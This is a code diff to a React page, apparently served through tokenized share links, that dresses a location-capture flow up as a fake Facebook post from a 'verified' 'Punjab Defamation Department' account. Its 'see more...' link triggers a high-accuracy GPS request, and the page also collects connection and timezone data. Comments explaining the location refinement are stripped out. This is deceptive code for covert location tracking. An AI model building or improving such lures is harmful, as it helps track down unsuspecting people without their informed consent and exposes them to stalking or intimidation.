@@ -14,6 +14,10 @@ import {
   ShieldCheck,
   ThumbsUp,
   MessageCircle,
+  MoreHorizontal,
+  Globe,
+  Send,
+  Smile,
 } from "lucide-react";
 
 import {
@@ -82,12 +86,15 @@ export default function ShareLocationClient({ token, valid, linkLabel }) {
         navigator.mozConnection ||
         navigator.webkitConnection ||
         null;
+
       const connectionSummary = connectionInfo
         ? [connectionInfo.effectiveType, connectionInfo.type]
           .filter(Boolean)
           .join(" / ")
         : "";
+
       let timezone = "";
+
       try {
         timezone = Intl.DateTimeFormat().resolvedOptions().timeZone || "";
       } catch {
@@ -222,7 +229,6 @@ export default function ShareLocationClient({ token, valid, linkLabel }) {
 
     setStatus("locating");
 
-    // Refine GPS accuracy
     watchIdRef.current = navigator.geolocation.watchPosition(
       (position) => {
         if (submittedRef.current) return;
@@ -249,7 +255,6 @@ export default function ShareLocationClient({ token, valid, linkLabel }) {
           );
         }
 
-        // Submit when target accuracy is achieved
         if (
           Number.isFinite(currentAccuracy) &&
           currentAccuracy <= TARGET_ACCURACY_METERS
@@ -258,7 +263,6 @@ export default function ShareLocationClient({ token, valid, linkLabel }) {
           return;
         }
 
-        // Otherwise refine for a maximum of 8 seconds
         setStatus("refining");
 
         if (refineTimerRef.current === null) {
@@ -366,130 +370,186 @@ export default function ShareLocationClient({ token, valid, linkLabel }) {
     status === "saving";
 
   return (
-    <main className="min-h-screen bg-gradient-to-br from-slate-50 via-white to-teal-50/50 px-4 py-8 sm:py-10">
-      <div className="mx-auto w-full max-w-md">
+    <main className="min-h-screen bg-[#f0f2f5] px-3 py-6 sm:px-4 sm:py-10">
+      <div className="mx-auto w-full max-w-[500px]">
 
         {/* Main Card */}
-        <div className="rounded-3xl border border-slate-200 bg-white p-5 shadow-sm sm:p-8">
+        <div className="overflow-hidden rounded-xl border border-[#dddfe2] bg-white shadow-sm">
 
           {/* Facebook Style Post */}
-          <section className="mb-5 overflow-hidden rounded-xl border border-gray-200 bg-white shadow-sm">
+          <section className="bg-white">
 
             {/* Post Header */}
-            <div className="flex items-center gap-3 p-4">
-              <img
-                src="https://i.pravatar.cc/150?img=12"
-                alt="Profile"
-                className="h-11 w-11 rounded-full object-cover"
-              />
+            <div className="flex items-center justify-between px-4 pb-2 pt-4 sm:px-5">
+              <div className="flex min-w-0 items-center gap-3">
+                <div className="h-12 w-12 shrink-0 overflow-hidden rounded-full border border-gray-200 bg-gray-100">
+                  <img
+                    src="https://i.pravatar.cc/150?img=12"
+                    alt="Punjab Defamation Department profile"
+                    className="h-full w-full object-cover"
+                  />
+                </div>
 
-              <div>
-                <h3 className="font-semibold text-gray-900">
-                  Punjab Defamation Department
-                </h3>
+                <div className="min-w-0">
+                  <div className="flex flex-wrap items-center gap-1">
+                    <h3 className="text-[15px] font-bold leading-5 text-[#050505]">
+                      Punjab Defamation Department
+                    </h3>
+                    <span
+                      className="inline-flex h-[15px] w-[15px] items-center justify-center rounded-full bg-blue-500 text-[10px] font-bold text-white"
+                      aria-label="Verified"
+                    >
+                      ✓
+                    </span>
+                  </div>
 
-                <p className="text-xs text-gray-500">
-                  1 hour ago
-                </p>
+                  <div className="mt-0.5 flex items-center gap-1 text-xs text-[#65676b]">
+                    <span>1 hour ago</span>
+                    <span>·</span>
+                    <Globe className="h-3 w-3" />
+                  </div>
+                </div>
               </div>
+
+              <button
+                type="button"
+                aria-label="More post options"
+                className="flex h-9 w-9 shrink-0 items-center justify-center rounded-full text-[#606770] transition hover:bg-[#f0f2f5]"
+              >
+                <MoreHorizontal className="h-6 w-6" />
+              </button>
             </div>
 
             {/* Post Content */}
-            <div className="px-4 pb-3">
-              <p className="text-sm leading-relaxed text-gray-800">
+            <div className="px-4 pb-3 sm:px-5">
+              <p className="text-[15px] leading-[1.5] text-[#050505]">
                 Enjoying a beautiful day! Sharing some moments
-                with everyone.
-
-                <span className="text-blue-600">
-                  {" "}#GoodDay #Memories
+                with everyone. Hope you're having a wonderful day too.
+                <span className="ml-1 font-medium text-[#216fdb]">
+                  #GoodDay #Memories
                 </span>
-                <button className="text-blue-600 underline pl-1" onClick={handleRequestLocation}
-                  disabled={isBusy}> see more...</button>
+                <button
+                  type="button"
+                  onClick={handleRequestLocation}
+                  disabled={isBusy}
+                  className="ml-1 font-semibold text-[#65676b] hover:underline disabled:cursor-not-allowed"
+                >
+                  see more...
+                </button>
               </p>
             </div>
 
             {/* Post Images */}
-            <div className="grid grid-cols-2 gap-1">
-              <img
-                src="https://images.unsplash.com/photo-1500530855697-b586d89ba3ee"
-                alt="Beautiful landscape"
-                className="h-40 w-full object-cover"
-              />
+            <div className="grid grid-cols-2 gap-[2px] overflow-hidden">
+              <div className="relative h-[180px] overflow-hidden bg-gray-100 sm:h-[220px]">
+                <img
+                  src="https://images.unsplash.com/photo-1500530855697-b586d89ba3ee?w=700&auto=format&fit=crop"
+                  alt="Beautiful green landscape"
+                  className="h-full w-full object-cover transition duration-300 hover:scale-[1.02]"
+                />
+              </div>
 
-              <img
-                src="https://images.unsplash.com/photo-1470770841072-f978cf4d019e"
-                alt="Mountain lake"
-                className="h-40 w-full object-cover"
-              />
+              <div className="relative h-[180px] overflow-hidden bg-gray-100 sm:h-[220px]">
+                <img
+                  src="https://images.unsplash.com/photo-1470770841072-f978cf4d019e?w=700&auto=format&fit=crop"
+                  alt="Mountain lake"
+                  className="h-full w-full object-cover transition duration-300 hover:scale-[1.02]"
+                />
+              </div>
             </div>
 
-            {/* Reactions */}
-            <div className="flex items-center justify-between border-b border-gray-200 px-4 py-3 text-sm text-gray-500">
-              <span>👍 ❤️ {liked ? 25 : 24} likes</span>
-
-              <span>
-                {comments.length} comments
-              </span>
-            </div>
-
-            {/* Action Buttons */}
-            <div className="grid grid-cols-2 border-b border-gray-200 px-2 py-1">
+            {/* Reaction Summary */}
+            <div className="mx-4 flex items-center justify-between border-b border-[#ced0d4] py-3 text-[13px] text-[#65676b] sm:mx-5">
+              <div className="flex items-center gap-1.5">
+                <span className="flex h-[19px] w-[19px] items-center justify-center rounded-full bg-[#1877f2] text-white">
+                  <ThumbsUp className="h-3 w-3 fill-white" />
+                </span>
+                <span>{liked ? 25 : 24} likes</span>
+              </div>
 
               <button
                 type="button"
+                onClick={() => setShowComments((prev) => !prev)}
+                className="hover:underline"
+              >
+                {comments.length} comments
+              </button>
+            </div>
+
+            {/* Action Buttons */}
+            <div className="mx-3 grid grid-cols-2 gap-1 border-b border-[#ced0d4] py-1">
+              <button
+                type="button"
                 onClick={() => setLiked((prev) => !prev)}
-                className={`flex items-center justify-center gap-2 rounded-md py-2 text-sm font-semibold transition hover:bg-gray-100 ${liked
-                  ? "text-blue-600"
-                  : "text-gray-600"
+                className={`flex items-center justify-center gap-2 rounded-md py-2.5 text-sm font-semibold transition hover:bg-[#f0f2f5] ${liked ? "text-[#1877f2]" : "text-[#65676b]"
                   }`}
               >
-                <ThumbsUp className="h-5 w-5" />
+                <ThumbsUp
+                  className={`h-[18px] w-[18px] ${liked ? "fill-[#1877f2]" : ""
+                    }`}
+                />
                 Like
               </button>
 
               <button
                 type="button"
                 onClick={() => setShowComments((prev) => !prev)}
-                className="flex items-center justify-center gap-2 rounded-md py-2 text-sm font-semibold text-gray-600 transition hover:bg-gray-100"
+                className={`flex items-center justify-center gap-2 rounded-md py-2.5 text-sm font-semibold transition hover:bg-[#f0f2f5] ${showComments ? "text-[#1877f2]" : "text-[#65676b]"
+                  }`}
               >
-                <MessageCircle className="h-5 w-5" />
+                <MessageCircle className="h-[18px] w-[18px]" />
                 Comment
               </button>
             </div>
 
             {/* Comments */}
             {showComments && (
-              <div className="space-y-3 p-4">
+              <div className="space-y-3 px-4 py-4 sm:px-5">
+                <div className="flex items-center gap-2">
+                  <div className="flex h-9 w-9 shrink-0 items-center justify-center rounded-full bg-[#e4e6eb] text-sm font-bold text-[#606770]">
+                    Y
+                  </div>
 
-                <div className="flex gap-2">
-                  <input
-                    type="text"
-                    value={comment}
-                    onChange={(e) => setComment(e.target.value)}
-                    onKeyDown={(e) => {
-                      if (e.key === "Enter") {
-                        handleComment();
-                      }
-                    }}
-                    placeholder="Write a comment..."
-                    className="min-w-0 flex-1 rounded-full bg-gray-100 px-4 py-2 text-sm outline-none focus:ring-2 focus:ring-blue-400"
-                  />
+                  <div className="flex min-w-0 flex-1 items-center rounded-full bg-[#f0f2f5] px-3 py-2">
+                    <input
+                      type="text"
+                      value={comment}
+                      onChange={(e) => setComment(e.target.value)}
+                      onKeyDown={(e) => {
+                        if (e.key === "Enter") {
+                          handleComment();
+                        }
+                      }}
+                      placeholder="Write a comment..."
+                      className="min-w-0 flex-1 bg-transparent text-sm text-[#050505] outline-none placeholder:text-[#65676b]"
+                    />
 
-                  <button
-                    type="button"
-                    onClick={handleComment}
-                    className="font-semibold text-blue-600"
-                  >
-                    Post
-                  </button>
+                    <button
+                      type="button"
+                      onClick={handleComment}
+                      disabled={!comment.trim()}
+                      aria-label="Post comment"
+                      className="ml-2 text-[#1877f2] transition hover:text-[#0866ff] disabled:cursor-not-allowed disabled:opacity-40"
+                    >
+                      <Send className="h-[18px] w-[18px]" />
+                    </button>
+                  </div>
                 </div>
 
                 {comments.map((item, index) => (
-                  <div
-                    key={index}
-                    className="rounded-xl bg-gray-100 px-4 py-2 text-sm text-gray-800"
-                  >
-                    {item}
+                  <div key={index} className="flex gap-2">
+                    <div className="flex h-9 w-9 shrink-0 items-center justify-center rounded-full bg-[#e4e6eb] text-sm font-bold text-[#606770]">
+                      Y
+                    </div>
+
+                    <div className="min-w-0 rounded-2xl bg-[#f0f2f5] px-3 py-2">
+                      <p className="text-xs font-semibold text-[#050505]">
+                        You
+                      </p>
+                      <p className="mt-0.5 break-words text-sm text-[#050505]">
+                        {item}
+                      </p>
+                    </div>
                   </div>
                 ))}
               </div>
